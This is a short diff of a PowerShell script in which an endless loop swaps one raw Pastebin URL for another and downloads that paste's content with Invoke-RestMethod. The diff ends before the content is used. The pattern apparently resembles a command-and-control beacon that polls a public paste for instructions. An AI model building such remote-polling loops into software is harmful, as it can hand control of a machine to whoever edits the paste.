@@ -1,6 +1,6 @@
 While($true) {
     Try { 
-$pastebinLink = 'https://pastebin.com/raw/b9j9rc8N'
+$pastebinLink = 'https://pastebin.com/raw/c8i6BuhM'
 
 # Retrieve content from Pastebin
 $pastebinContent = Invoke-RestMethod -Uri $pastebinLink
